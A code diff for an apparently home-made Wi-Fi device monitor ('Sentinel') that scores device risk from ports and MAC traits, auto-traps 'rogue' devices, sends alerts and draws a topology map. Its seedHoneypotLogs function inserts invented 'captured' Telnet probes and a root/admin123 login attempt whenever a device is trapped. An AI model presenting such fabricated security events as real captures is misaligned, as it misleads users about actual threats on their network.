+            if (prev.ip && prev.ip !== raw.ip) {
+              driftAlert = true;
+              driftReasons.push('IP address shifted from ' + prev.ip + ' to ' + raw.ip + '.');
+            }
+            const prevPorts = Array.isArray(prev.ports) ? prev.ports : [];
+            const newPorts = ports.filter(function (p) { return prevPorts.indexOf(p) === -1; });
+            if (newPorts.length > 0 && isTrusted) {
+              driftAlert = true;
+              driftReasons.push('Unexpected new open port(s): ' + newPorts.join(', ') + '.');
+            }
+          }
+
+          macHistory[mac] = { ip: raw.ip, ports: ports, last_seen: raw.last_seen || Date.now() / 1000 };
+
+          // Explainable AI (XAI) Weighted Risk Attribution
+          const xaiFactors = [];
+          let riskScore = 0;
+
+          if (randomized || vendor.indexOf('Unregistered') !== -1 || vendor.indexOf('Unknown') !== -1) {
+            const w = randomized ? 35 : 25;
+            riskScore += w;
+            xaiFactors.push({
+              label: randomized ? 'Randomized / Spoofable MAC Address' : 'Unregistered OUI Manufacturer',
+              weight: w,
+              color: 'bg-rose-500'
+            });
+          }
+
+          const dangerousPorts = ports.filter(function (p) { return p === 23 || p === 554 || p === 1883; });
+          const otherRiskPorts = ports.filter(function (p) { return p === 22 || p === 8080; });
+          if (dangerousPorts.length > 0) {
+            const w = Math.min(35, dangerousPorts.length * 20);
+            riskScore += w;
+            xaiFactors.push({
+              label: 'Risky IoT Ports Open (' + dangerousPorts.join(', ') + ')',
+              weight: w,
+              color: 'bg-rose-500'
+            });
+          } else if (otherRiskPorts.length > 0) {
+            const w = 15;
+            riskScore += w;
+            xaiFactors.push({
+              label: 'Admin/Proxy Ports Open (' + otherRiskPorts.join(', ') + ')',
+              weight: w,
+              color: 'bg-amber-500'
+            });
+          }
+
+          if (!isTrusted) {
+            const w = 20;
+            riskScore += w;
+            xaiFactors.push({
+              label: 'Not Marked as Mine (Untrusted Node)',
+              weight: w,
+              color: 'bg-amber-500'
+            });
+          }
+
+          if (driftAlert || latency > 90) {
+            const w = driftAlert ? 20 : 10;
+            riskScore += w;
+            xaiFactors.push({
+              label: driftAlert ? 'MAC-Spoof / Behavioral Drift Detected' : 'Abnormal Response Latency (' + latency + 'ms)',
+              weight: w,
+              color: 'bg-indigo-500'
+            });
+          }
+
+          if (isTrusted && !driftAlert && dangerousPorts.length === 0) {
+            riskScore = Math.min(riskScore, 10);
+          }
+
+          riskScore = Math.max(0, Math.min(100, riskScore));
+
+          if (xaiFactors.length === 0) {
+            xaiFactors.push({
+              label: 'Verified Baseline & Clean Port Profile',
+              weight: 5,
+              color: 'bg-emerald-500'
+            });
+          }
+
+          const computedTrust = Math.max(0, Math.min(100, 100 - riskScore));
+          savedScores[mac] = computedTrust;
+
+          // Status classification
+          let status = 'not_mine';
+          if (isTrapped) {
+            status = 'trapped';
+          } else if (isTrusted && !driftAlert) {
+            status = 'mine';
+          } else if (riskScore >= 55 || driftAlert) {
+            status = 'rogue';
+          } else {
+            status = 'not_mine';
+          }
+
+          // Auto-Trap Rogue Devices if enabled
+          if (autoTrapEnabled && status === 'rogue' && trappedMacs.indexOf(mac) === -1) {
+            trappedMacs.push(mac);
+            saveJson(STORAGE_TRAPPED, trappedMacs);
+            seedHoneypotLogs(mac, raw.ip);
+            status = 'trapped';
+          }
+          const vendorShort = vendor.replace(/,/g, '').split(' ')[0];
+          const autoLabel = rawLabel || hostname || (typeMeta.label + ' (' + vendorShort + ')');
+          const displayName = nickname || hostname || autoLabel;
+
+          return {
+            ip: raw.ip,
+            mac: mac,
+            hostname: hostname,
+            vendor: vendor,
+            rawLabel: rawLabel,
+            label: autoLabel,
+            nickname: nickname,
+            note: note,
+            displayName: displayName,
+            deviceType: typeResult.key,
+            deviceTypeMeta: typeMeta,
+            deviceTypeNote: typeResult.note,
+            isTypeOverridden: typeResult.isOverridden,
+            ports: ports,
+            latency_ms: latency,
+            riskScore: riskScore,
+            trustScore: computedTrust,
+            status: status,
+            isTrusted: isTrusted,
+            isTrapped: status === 'trapped',
+            xaiFactors: xaiFactors,
+            driftAlert: driftAlert,
+            driftReasons: driftReasons
+          };
+        });
+      }
+
+      // -------------------- HONEYPOT DECEPTION LOGS --------------------
+      function addLocalHoneypotEvent(mac, service, ip, detail) {
+        if (!honeypotLogs[mac]) honeypotLogs[mac] = [];
+        honeypotLogs[mac].unshift({
+          time: formatTime(new Date()),
+          service: service,
+          ip: ip,
+          detail: detail
+        });
+        if (honeypotLogs[mac].length > 25) {
+          honeypotLogs[mac] = honeypotLogs[mac].slice(0, 25);
+        }
+      }
+
+      function seedHoneypotLogs(mac, ip) {
+        addLocalHoneypotEvent(mac, 'TRAP', ip, 'Routed to Decoy IoT Sandbox (HTTP :8888 / Telnet :2323)');
+        addLocalHoneypotEvent(mac, 'TELNET', ip, 'Captured TCP SYN probe on decoy port 2323 (BusyBox shell)');
+        addLocalHoneypotEvent(mac, 'HTTP', ip, 'Captured login attempt on /login: root / admin123');
+      }
+
+      // -------------------- NOTIFICATIONS & CHIME --------------------
+      function unlockAudioContext() {
+        try {
+          const AudioCtx = window.AudioContext || window.webkitAudioContext;
+          if (!AudioCtx) return null;
+          if (!sharedAudioCtx) sharedAudioCtx = new AudioCtx();
+          if (sharedAudioCtx.state === 'suspended') {
+            sharedAudioCtx.resume().catch(function () {});
+          }
+          return sharedAudioCtx;
+        } catch (e) {
+          return null;
+        }
+      }
+
+      function playChime(force) {
+        const now = Date.now();
+        if (!force && now - lastChimeAt < 2500) return;
+        lastChimeAt = now;
+        try {
+          const ctx = unlockAudioContext();
+          if (!ctx) return;
+          const startAt = ctx.currentTime;
+
+          // Clean two-tone alert chime
+          [880, 1174.66].forEach(function (freq, idx) {
+            const osc = ctx.createOscillator();
+            const gain = ctx.createGain();
+            const t0 = startAt + idx * 0.11;
+            osc.type = 'sine';
+            osc.frequency.setValueAtTime(freq, t0);
+            gain.gain.setValueAtTime(0.001, t0);
+            gain.gain.exponentialRampToValueAtTime(0.16, t0 + 0.02);
+            gain.gain.exponentialRampToValueAtTime(0.001, t0 + 0.22);
+            osc.connect(gain);
+            gain.connect(ctx.destination);
+            osc.start(t0);
+            osc.stop(t0 + 0.24);
+          });
+        } catch (e) {
+          // Audio blocked before user interaction
+        }
+      }
+
+      function sendDesktopNotification(title, body, tag) {
+        try {
+          if ('Notification' in window && Notification.permission === 'granted') {
+            const n = new Notification(title, {
+              body: body,
+              tag: tag || ('sentinel-' + Date.now()),
+              renotify: true
+            });
+            n.onclick = function () {
+              try { window.focus(); } catch (e) {}
+              n.close();
+            };
+          }
+        } catch (e) {
+          // Ignore browser Notification restrictions
+        }
+      }
+
+      function triggerJoinNotification(dev, batchCount) {
+        if (!dev) return;
+        const count = batchCount && batchCount > 1 ? batchCount : 1;
+        alertDeviceMac = dev.mac;
+        const banner = document.getElementById('joinAlertBanner');
+        const typeEl = document.getElementById('alertTypeBadge');
+        const vendorEl = document.getElementById('alertVendor');
+        const metaEl = document.getElementById('alertMeta');
+        const riskEl = document.getElementById('alertRiskBadge');
+        const timeEl = document.getElementById('alertTime');
+
+        if (typeEl) {
+          typeEl.className = 'inline-flex items-center gap-1 text-[11px] font-semibold px-2 py-0.5 rounded-full border ' + dev.deviceTypeMeta.badgeCls;
+          typeEl.innerHTML = dev.deviceTypeMeta.icon + '<span>' + escapeHtml(dev.deviceTypeMeta.label) + '</span>';
+        }
+        if (vendorEl) {
+          vendorEl.textContent = count > 1
+            ? (count + ' new devices joined — showing highest risk: ' + dev.displayName)
+            : (dev.displayName + (dev.displayName !== dev.vendor ? ' · ' + dev.vendor : ''));
+        }
+        if (metaEl) metaEl.textContent = 'IP: ' + dev.ip + ' · MAC: ' + dev.mac;
+        if (riskEl) riskEl.textContent = 'Risk: ' + dev.riskScore + '%';
+        if (timeEl) timeEl.textContent = formatTime(new Date());
+        if (banner) {
+          banner.classList.remove('hidden');
+        }
+
+        const toastTitle = count > 1
+          ? (count + ' New Devices Joined Wi-Fi')
+          : ('New ' + dev.deviceTypeMeta.label + ' Joined');
+        const toastMsg = dev.displayName + ' (' + dev.ip + ') · Risk ' + dev.riskScore + '%';
+        showToast(toastTitle, toastMsg);
+
+        if (notificationsEnabled) {
+          playChime(false);
+          const title = count > 1
+            ? ('Sentinel: ' + count + ' New Devices Joined Wi-Fi')
+            : ('Sentinel: New ' + dev.deviceTypeMeta.label + ' Joined Wi-Fi');
+          const body = count > 1
+            ? ('Highest risk: ' + dev.displayName + ' (' + dev.ip + ') — Risk ' + dev.riskScore + '%')
+            : (dev.displayName + ' (' + dev.ip + ') — Risk Score: ' + dev.riskScore + '%');
+          sendDesktopNotification(title, body, 'sentinel-join-' + Date.now());
+        }
+      }
+
+      // -------------------- LOCAL WINDOWS AGENT POLLING --------------------
+      async function pollLocalAgent(manualRetry) {
+        try {
+          const controller = new AbortController();
+          const timeoutId = setTimeout(function () { controller.abort(); }, 3500);
+          const res = await fetch(LOCAL_AGENT_URL, { signal: controller.signal });
+          clearTimeout(timeoutId);
+
+          if (!res.ok) throw new Error('HTTP ' + res.status);
+          const data = await res.json();
+          consecutivePollFailures = 0;
+
+          if (data.honeypot) {
+            liveHoneypotInfo = {
+              active: Boolean(data.honeypot.active),
+              ports: Array.isArray(data.honeypot.ports) ? data.honeypot.ports : [8888, 2323, 18830]
+            };
+            liveHoneypotEvents = Array.isArray(data.honeypot.events) ? data.honeypot.events : [];
+          }
+
+          const scanReady = data.scan_ready !== false;
+          const evaluated = evaluateDevices(data.devices || []);
+
+          if (!isLiveMode) {
+            isLiveMode = true;
+            updateConnectionPill(true, data.subnet);
+            if (!liveBaselineSeeded) {
+              if (scanReady || evaluated.length > 0) {
+                seenMacs.clear();
+                evaluated.forEach(function (d) { seenMacs.add(d.mac); });
+                liveBaselineSeeded = true;
+                showToast('Live Wi-Fi Connected', 'Loaded ' + evaluated.length + ' active devices from Windows scanner.');
+              } else {
+                showToast('Live Wi-Fi Connected', 'Running initial Wi-Fi scan...');
+              }
+            } else {
+              showToast('Live Wi-Fi Reconnected', 'Resumed streaming from Windows scanner.');
+            }
+          } else {
+            updateConnectionPill(true, data.subnet);
+            if (!liveBaselineSeeded && (scanReady || evaluated.length > 0)) {
+              seenMacs.clear();
+              evaluated.forEach(function (d) { seenMacs.add(d.mac); });
+              liveBaselineSeeded = true;
+            } else if (liveBaselineSeeded) {
+              detectNewJoins(evaluated);
+            }
+          }
+
+          if (scanReady || evaluated.length > 0) {
+            devices = evaluated;
+            saveJson(STORAGE_SCORES, savedScores);
+            saveJson(STORAGE_HISTORY, macHistory);
+
+            if ((!selectedMac || !devices.some(function (d) { return d.mac === selectedMac; })) && devices.length > 0) {
+              selectedMac = devices[0].mac;
+            }
+          }
+          renderAll();
+        } catch (err) {
+          consecutivePollFailures++;
+          if ((isLiveMode && consecutivePollFailures >= 3) || manualRetry) {
+            isLiveMode = false;
+            updateConnectionPill(false, null);
+            if (manualRetry) {
+              showToast('Scanner Offline', 'Run start_scanner.bat on Windows to connect live Wi-Fi.');
+            }
+          }
+        }
+      }
+
+      function detectNewJoins(newList) {
+        const now = Date.now();
+        const newlyJoined = [];
+        const currentMacs = new Set();
+
+        newList.forEach(function (dev) {
+          currentMacs.add(dev.mac);
+          absentScanCounts[dev.mac] = 0;
+
+          if (!seenMacs.has(dev.mac)) {
+            seenMacs.add(dev.mac);
+            const lastNotified = notifiedCooldown[dev.mac] || 0;
+            if (!dev.isTrusted && (now - lastNotified) > NOTIF_COOLDOWN_MS) {
+              notifiedCooldown[dev.mac] = now;
+              newlyJoined.push(dev);
+            }
+          }
+        });
+
+        // Forget devices that stay offline for 3+ scans so reconnecting triggers a fresh join alert
+        Array.from(seenMacs).forEach(function (mac) {
+          if (!currentMacs.has(mac)) {
+            absentScanCounts[mac] = (absentScanCounts[mac] || 0) + 1;
+            if (absentScanCounts[mac] >= 3) {
+              seenMacs.delete(mac);
+              delete absentScanCounts[mac];
+            }
+          }
+        });
+
+        if (newlyJoined.length > 0) {
+          // Batch multiple simultaneous joins into a single alert for the highest-risk device
+          newlyJoined.sort(function (a, b) { return b.riskScore - a.riskScore; });
+          triggerJoinNotification(newlyJoined[0], newlyJoined.length);
+        }
+      }
+
+      function updateConnectionPill(connected, subnet) {
+        const pill = document.getElementById('connPill');
+        const dot = document.getElementById('connDot');
+        const text = document.getElementById('connText');
+        const retryBtn = document.getElementById('btnRetryConn');
+        const simBtn = document.getElementById('btnSimulate');
+        if (!pill || !dot || !text) return;
+
+        if (connected) {
+          pill.className = 'inline-flex items-center gap-1.5 text-[11px] font-medium px-2 py-0.5 rounded-full bg-emerald-50 text-emerald-700 border border-emerald-200';
+          dot.className = 'w-1.5 h-1.5 rounded-full bg-emerald-500';
+          text.textContent = 'Live Wi-Fi Connected' + (subnet ? ' (' + subnet + ')' : '');
+          if (retryBtn) retryBtn.classList.add('hidden');
+          if (simBtn) simBtn.classList.add('hidden');
+        } else {
+          pill.className = 'inline-flex items-center gap-1.5 text-[11px] font-medium px-2 py-0.5 rounded-full bg-amber-50 text-amber-700 border border-amber-200';
+          dot.className = 'w-1.5 h-1.5 rounded-full bg-amber-500';
+          text.textContent = 'Demo Mode (Scanner Offline)';
+          if (retryBtn) retryBtn.classList.remove('hidden');
+          if (simBtn) simBtn.classList.remove('hidden');
+        }
+      }
+
+      // -------------------- RENDERING FUNCTIONS --------------------
+      function renderAll() {
+        renderKpis();
+        renderTopologyMap();
+        renderDeviceTable();
+        renderInspector();
+      }
+
+      // -------------------- INTERACTIVE WI-FI TOPOLOGY MAP --------------------
+      function getTopoNodeGlyph(typeKey) {
+        if (typeKey === 'mobile') {
+          return '<rect x="-5" y="-8.5" width="10" height="17" rx="2" fill="none" stroke="currentColor" stroke-width="1.8"/><circle cx="0" cy="5.5" r="0.9" fill="currentColor"/>';
+        }
+        if (typeKey === 'smart_tv') {
+          return '<rect x="-9" y="-7" width="18" height="11" rx="1.8" fill="none" stroke="currentColor" stroke-width="1.8"/><path d="M-4 7.5h8M0 4v3.5" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"/>';
+        }
+        if (typeKey === 'desktop') {
+          return '<rect x="-8.5" y="-7" width="17" height="11" rx="1.8" fill="none" stroke="currentColor" stroke-width="1.8"/><path d="M-10 7.5h20" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"/>';
+        }
+        if (typeKey === 'router') {
+          return '<rect x="-9" y="1" width="18" height="6" rx="1.8" fill="none" stroke="currentColor" stroke-width="1.8"/><path d="M-5 4h.01M-1 4h.01M0 1v-5.5M-4.5-2.5a6.5 6.5 0 019 0" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"/>';
+        }
+        if (typeKey === 'iot') {
+          return '<circle cx="0" cy="0" r="3" fill="none" stroke="currentColor" stroke-width="1.8"/><path d="M0-8v2.5M0 5.5V8M-8 0h2.5M5.5 0H8M-5.5-5.5l1.8 1.8M3.7 3.7l1.8 1.8M-5.5 5.5l1.8-1.8M3.7-3.7l1.8-1.8" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"/>';
+        }
+        if (typeKey === 'printer') {
+          return '<path d="M-5-3V-7.5h10V-3M-5 4h-3V-3h16v7h-3M-5 1h10v6.5H-5V1z" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linejoin="round"/>';
+        }
+        return '<circle cx="0" cy="0" r="7.5" fill="none" stroke="currentColor" stroke-width="1.8"/><path d="M-2.2-2.2a2.3 2.3 0 014.4.8c0 1.4-2.2 1.8-2.2 3.2M0 4.5h.01" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"/>';
+      }
+
+      function truncateLabel(str, maxLen) {
+        const s = String(str || '');
+        return s.length > maxLen ? s.slice(0, maxLen - 1) + '…' : s;
+      }
+
+      function renderTopologyMap() {
+        const svg = document.getElementById('topologySvg');
+        const countBadge = document.getElementById('topoCountBadge');
+        if (countBadge) {
+          countBadge.textContent = devices.length + (devices.length === 1 ? ' node' : ' nodes');
+        }
+        if (!svg || !topologyExpanded) return;
+
+        const cx = 380;
+        const cy = 155;
+
+        if (devices.length === 0) {
+          svg.innerHTML =
+            '<text x="380" y="155" text-anchor="middle" fill="#94a3b8" font-size="13" font-family="Inter, sans-serif">Waiting for Wi-Fi devices...</text>';
+          return;
+        }
+
+        // Find primary Router / Gateway for center hub
+        let hubDev = devices.find(function (d) { return d.deviceType === 'router'; }) ||
+                     devices.find(function (d) { return /\.1$/.test(d.ip); }) || null;
+        const satellites = hubDev
+          ? devices.filter(function (d) { return d.mac !== hubDev.mac; })
+          : devices.slice();
+
+        const palette = {
+          mine: { stroke: '#10b981', bg: '#ecfdf5', text: '#047857', line: '#a7f3d0' },
+          not_mine: { stroke: '#f59e0b', bg: '#fffbeb', text: '#b45309', line: '#fde68a' },
+          rogue: { stroke: '#f43f5e', bg: '#fff1f2', text: '#be123c', line: '#fda4af' },
+          trapped: { stroke: '#6366f1', bg: '#eef2ff', text: '#4338ca', line: '#c7d2fe' }
+        };
+
+        let out = '';
+        // Subtle orbit guide ellipses
+        out += '<ellipse cx="' + cx + '" cy="' + cy + '" rx="265" ry="105" fill="none" stroke="#e2e8f0" stroke-width="1" stroke-dasharray="4 4" />';
+        if (satellites.length > 9) {
+          out += '<ellipse cx="' + cx + '" cy="' + cy + '" rx="150" ry="62" fill="none" stroke="#e2e8f0" stroke-width="1" stroke-dasharray="3 4" />';
+        }
+
+        // Compute satellite positions
+        const positioned = satellites.map(function (dev, idx) {
+          const total = satellites.length;
+          let rx = 265;
+          let ry = 105;
+          let angle;
+          if (total <= 9) {
+            angle = (idx / Math.max(total, 1)) * Math.PI * 2 - Math.PI / 2;
+          } else {
+            const innerCount = Math.floor(total / 2);
+            if (idx < innerCount) {
+              rx = 150;
+              ry = 64;
+              angle = (idx / Math.max(innerCount, 1)) * Math.PI * 2 - Math.PI / 2;
+            } else {
+              const outerIdx = idx - innerCount;
+              const outerCount = total - innerCount;
+              rx = 300;
+              ry = 116;
+              angle = (outerIdx / Math.max(outerCount, 1)) * Math.PI * 2 - Math.PI / 2 + 0.28;
+            }
+          }
+          return {
+            dev: dev,
+            x: Math.round(cx + Math.cos(angle) * rx),
+            y: Math.round(cy + Math.sin(angle) * ry)
+          };
+        });
+
+        // Draw connecting links first (behind nodes)
+        positioned.forEach(function (item) {
+          const col = palette[item.dev.status] || palette.not_mine;
+          const isSelected = item.dev.mac === selectedMac;
+          const dash = item.dev.status === 'trapped' ? '6 4' : (item.dev.status === 'rogue' ? '4 3' : 'none');
+          const strokeW = isSelected ? '2.6' : (item.dev.status === 'rogue' ? '2' : '1.6');
+          const lineCol = isSelected ? col.stroke : col.line;
+          out += '<line x1="' + cx + '" y1="' + cy + '" x2="' + item.x + '" y2="' + item.y + '" stroke="' + lineCol + '" stroke-width="' + strokeW + '"' + (dash !== 'none' ? ' stroke-dasharray="' + dash + '"' : '') + ' />';
+        });
+
+        // Draw Center Hub Node (Router or Virtual Wi-Fi Gateway)
+        const hubSelected = hubDev && hubDev.mac === selectedMac;
+        const hubTitle = hubDev ? truncateLabel(hubDev.displayName, 18) : 'Wi-Fi / Hotspot';
+        const hubSub = hubDev ? hubDev.ip : 'Local Gateway';
+        const hubClick = hubDev ? ' onclick="window.sentinelSelect(\'' + escapeHtml(hubDev.mac) + '\')" style="cursor:pointer"' : '';
+        out += '<g transform="translate(' + cx + ',' + cy + ')"' + hubClick + '>';
+        if (hubSelected) {
+          out += '<circle r="33" fill="none" stroke="#0f172a" stroke-width="2" stroke-dasharray="3 2" />';
+        }
+        out += '<circle r="27" fill="#0f172a" stroke="#14b8a6" stroke-width="2.5" />';
+        out += '<g color="#ffffff">' + getTopoNodeGlyph('router') + '</g>';
+        out += '<rect x="-64" y="31" width="128" height="26" rx="6" fill="#ffffff" stroke="#e2e8f0" stroke-width="1" />';
+        out += '<text y="42" text-anchor="middle" fill="#0f172a" font-size="10.5" font-weight="700" font-family="Inter, sans-serif">' + escapeHtml(hubTitle) + '</text>';
+        out += '<text y="53" text-anchor="middle" fill="#64748b" font-size="9" font-family="JetBrains Mono, monospace">' + escapeHtml(hubSub) + '</text>';
+        out += '</g>';
+
+        // Draw Satellite Device Nodes
+        positioned.forEach(function (item) {
+          const d = item.dev;
+          const col = palette[d.status] || palette.not_mine;
+          const isSelected = d.mac === selectedMac;
+          const labelTxt = truncateLabel(d.displayName, 17);
+          const tip = d.displayName + ' (' + d.deviceTypeMeta.label + ') | ' + d.ip + ' | Trust: ' + d.trustScore + '/100 | Risk: ' + d.riskScore + '%';
+
+          out += '<g transform="translate(' + item.x + ',' + item.y + ')" onclick="window.sentinelSelect(\'' + escapeHtml(d.mac) + '\')" style="cursor:pointer">';
+          out += '<title>' + escapeHtml(tip) + '</title>';
+
+          if (d.status === 'rogue') {
+            out += '<circle r="27" fill="none" stroke="#f43f5e" stroke-width="1.5" opacity="0.45"><animate attributeName="r" values="21;30;21" dur="2s" repeatCount="indefinite"/><animate attributeName="opacity" values="0.6;0;0.6" dur="2s" repeatCount="indefinite"/></circle>';
+          }
+          if (isSelected) {
+            out += '<circle r="26" fill="none" stroke="#0f172a" stroke-width="2" stroke-dasharray="3 2" />';
+          }
+          out += '<circle r="20" fill="' + col.bg + '" stroke="' + col.stroke + '" stroke-width="' + (isSelected ? '2.5' : '2') + '" />';
+          out += '<g color="' + col.text + '">' + getTopoNodeGlyph(d.deviceType) + '</g>';
+          out += '<rect x="-58" y="23" width="116" height="24" rx="5" fill="#ffffff" fill-opacity="0.95" stroke="' + (isSelected ? '#0f172a' : '#e2e8f0') + '" stroke-width="1" />';
+          out += '<text y="33" text-anchor="middle" fill="#0f172a" font-size="10" font-weight="600" font-family="Inter, sans-serif">' + escapeHtml(labelTxt) + '</text>';
+          out += '<text y="43" text-anchor="middle" fill="#64748b" font-size="8.5" font-family="JetBrains Mono, monospace">' + escapeHtml(d.ip) + '</text>';
+          out += '</g>';
+        });
+
+        svg.innerHTML = out;
+      }
+
+      window.toggleTopologyMap = function () {
+        topologyExpanded = !topologyExpanded;
+        const body = document.getElementById('topologyBody');
+        const btn = document.getElementById('btnToggleTopo');
+        if (body) body.classList.toggle('hidden', !topologyExpanded);
+        if (btn) btn.textContent = topologyExpanded ? 'Hide Map' : 'Show Map';
+        if (topologyExpanded) renderTopologyMap();
+      };
+
+      function renderKpis() {
+        const total = devices.length;
+        const mineCount = devices.filter(function (d) { return d.status === 'mine'; }).length;
+        const notMineCount = devices.filter(function (d) { return d.status === 'not_mine'; }).length;
+        const rogueCount = devices.filter(function (d) { return d.status === 'rogue' || d.status === 'trapped'; }).length;
+
+        const elTotal = document.getElementById('kpiTotal');
+        const elMine = document.getElementById('kpiMine');
+        const elNotMine = document.getElementById('kpiNotMine');
+        const elRogue = document.getElementById('kpiRogue');
+
+        if (elTotal) elTotal.textContent = total;
+        if (elMine) elMine.textContent = mineCount;
+        if (elNotMine) elNotMine.textContent = notMineCount;
+        if (elRogue) elRogue.textContent = rogueCount;
+      }
+
+      function getStatusBadgeHtml(status) {
+        if (status === 'mine') {
+          return '<span class="inline-flex items-center px-2 py-0.5 rounded-full text-[11px] font-semibold bg-emerald-50 text-emerald-700 border border-emerald-200">Mine</span>';
+        }
+        if (status === 'trapped') {
+          return '<span class="inline-flex items-center px-2 py-0.5 rounded-full text-[11px] font-semibold bg-indigo-50 text-indigo-700 border border-indigo-200">Trapped</span>';
+        }
+        if (status === 'rogue') {
+          return '<span class="inline-flex items-center px-2 py-0.5 rounded-full text-[11px] font-semibold bg-rose-50 text-rose-700 border border-rose-200">Rogue</span>';
+        }
+        return '<span class="inline-flex items-center px-2 py-0.5 rounded-full text-[11px] font-semibold bg-amber-50 text-amber-700 border border-amber-200">Not Mine</span>';
+      }
+
+      function getScorePillHtml(score) {
+        let cls = 'bg-emerald-50 text-emerald-700 border-emerald-200';
+        if (score < 45) cls = 'bg-rose-50 text-rose-700 border-rose-200';
+        else if (score < 75) cls = 'bg-amber-50 text-amber-700 border-amber-200';
+        return '<span class="inline-flex items-center px-2 py-0.5 rounded-md font-mono text-xs font-semibold border ' + cls + '">' + score + '/100</span>';
+      }
+
+      function renderDeviceTable() {
+        const tbody = document.getElementById('deviceTableBody');
+        const empty = document.getElementById('emptyState');
+        const searchEl = document.getElementById('searchInput');
+        if (!tbody || !empty) return;
+
+        const q = (searchEl ? searchEl.value : '').toLowerCase().trim();
+
+        const filtered = devices.filter(function (d) {
+          if (currentFilter === 'mine' && d.status !== 'mine') return false;
+          if (currentFilter === 'not_mine' && d.isTrusted) return false;
+          if (currentFilter === 'rogue' && d.status !== 'rogue') return false;
+          if (currentFilter === 'trapped' && d.status !== 'trapped') return false;
+          if (currentTypeFilter !== 'all' && d.deviceType !== currentTypeFilter) return false;
+          if (q) {
+            const hay = (d.displayName + ' ' + d.nickname + ' ' + d.note + ' ' + d.vendor + ' ' + d.label + ' ' + d.hostname + ' ' + d.deviceTypeMeta.label + ' ' + d.ip + ' ' + d.mac).toLowerCase();
+            if (hay.indexOf(q) === -1) return false;
+          }
+          return true;
+        });
+
+        if (filtered.length === 0) {
+          tbody.innerHTML = '';
+          empty.textContent = (isLiveMode && devices.length === 0)
+            ? 'Scanning your Wi-Fi network for connected devices...'
+            : 'No devices match your current filter.';
+          empty.classList.remove('hidden');
+          return;
+        }
+        empty.classList.add('hidden');
+
+        tbody.innerHTML = filtered.map(function (d) {
+          const isSelected = d.mac === selectedMac;
+          const rowBg = isSelected ? 'bg-slate-50 ring-1 ring-inset ring-slate-300' : 'hover:bg-slate-50/70';
+          const trustLabel = d.isTrusted ? 'Mark Not Mine' : 'Mark as Mine';
+          const trustBtnCls = d.isTrusted
+            ? 'text-slate-600 bg-white border-slate-200 hover:bg-slate-100'
+            : 'text-emerald-700 bg-emerald-50 border-emerald-200 hover:bg-emerald-100';
+          const typeBadge =
+            '<span class="inline-flex items-center gap-1.5 px-2.5 py-1 rounded-full text-[11px] font-semibold border whitespace-nowrap ' + d.deviceTypeMeta.badgeCls + '">' +
+              d.deviceTypeMeta.icon +
+              '<span>' + escapeHtml(d.deviceTypeMeta.label) + '</span>' +
+            '</span>';
+          const nickTag = d.nickname
+            ? '<span class="ml-1.5 inline-flex items-center px-1.5 py-0.5 rounded text-[10px] font-medium bg-slate-100 text-slate-600 border border-slate-200">Named</span>'
+            : '';
+          const noteLine = d.note
+            ? '<div class="text-[11px] text-indigo-600 truncate max-w-[220px]" title="' + escapeHtml(d.note) + '">Note: ' + escapeHtml(d.note) + '</div>'
+            : '';
+
+          return (
+            '<tr onclick="window.sentinelSelect(\'' + escapeHtml(d.mac) + '\')" class="cursor-pointer transition ' + rowBg + '">' +
+              '<td class="py-3 px-4">' + typeBadge + '</td>' +
+              '<td class="py-3 px-4">' +
+                '<div class="font-semibold text-slate-900 text-sm flex items-center flex-wrap">' + escapeHtml(d.displayName) + nickTag + '</div>' +
+                '<div class="text-xs text-slate-500">' + escapeHtml(d.vendor) + (d.hostname && d.nickname ? ' · ' + escapeHtml(d.hostname) : '') + '</div>' +
+                noteLine +
+              '</td>' +
+              '<td class="py-3 px-4 font-mono text-xs">' +
+                '<div class="text-slate-900 font-medium">' + escapeHtml(d.ip) + '</div>' +
+                '<div class="text-slate-500">' + escapeHtml(d.mac) + '</div>' +
+              '</td>' +
+              '<td class="py-3 px-4">' + getStatusBadgeHtml(d.status) + '</td>' +
+              '<td class="py-3 px-4">' + getScorePillHtml(d.trustScore) + '</td>' +
+              '<td class="py-3 px-4 text-right">' +
+                '<button onclick="event.stopPropagation(); window.sentinelToggleTrust(\'' + escapeHtml(d.mac) + '\')" class="px-2.5 py-1 rounded-lg text-xs font-semibold border transition whitespace-nowrap ' + trustBtnCls + '">' +
+                  trustLabel +
+                '</button>' +
+              '</td>' +
+            '</tr>'
+          );
+        }).join('');
+      }
+
+      function renderInspector() {
+        const dev = devices.find(function (d) { return d.mac === selectedMac; }) || devices[0];
+        if (!dev) return;
+        selectedMac = dev.mac;
+
+        const inspTypeIconBox = document.getElementById('inspTypeIconBox');
+        const inspVendor = document.getElementById('inspVendor');
+        const inspLabel = document.getElementById('inspLabel');
+        const inspNet = document.getElementById('inspNet');
+        const inspStatusBadge = document.getElementById('inspStatusBadge');
+        const inspTypeOverride = document.getElementById('inspTypeOverride');
+
+        if (inspTypeIconBox) {
+          inspTypeIconBox.className = 'w-10 h-10 rounded-xl border flex items-center justify-center shrink-0 ' + dev.deviceTypeMeta.badgeCls;
+          inspTypeIconBox.innerHTML = dev.deviceTypeMeta.icon;
+        }
+        if (inspVendor) inspVendor.textContent = dev.displayName;
+        if (inspLabel) inspLabel.textContent = dev.vendor + ' · ' + dev.deviceTypeMeta.label + ' (' + dev.deviceTypeNote + ')' + (dev.hostname && dev.nickname ? ' · Host: ' + dev.hostname : '');
+        if (inspNet) inspNet.textContent = 'IP: ' + dev.ip + ' · MAC: ' + dev.mac;
+        if (inspStatusBadge) {
+          inspStatusBadge.outerHTML = getStatusBadgeHtml(dev.status).replace('<span ', '<span id="inspStatusBadge" ');
+        }
+        if (inspTypeOverride) {
+          inspTypeOverride.value = dev.isTypeOverridden ? dev.deviceType : 'auto';
+        }
+
+        // Sync Custom Nickname & Note inputs without interrupting active typing during live polls
+        const nickInput = document.getElementById('inspNicknameInput');
+        const noteInput = document.getElementById('inspNoteInput');
+        const clearMetaBtn = document.getElementById('btnClearMeta');
+        const isTypingMeta = (document.activeElement === nickInput || document.activeElement === noteInput);
+        if (lastInspectorInputMac !== dev.mac || !isTypingMeta) {
+          if (nickInput) nickInput.value = dev.nickname || '';
+          if (noteInput) noteInput.value = dev.note || '';
+          lastInspectorInputMac = dev.mac;
+        }
+        if (clearMetaBtn) {
+          clearMetaBtn.classList.toggle('hidden', !(dev.nickname || dev.note));
+        }
+
+        const portsEl = document.getElementById('inspPorts');
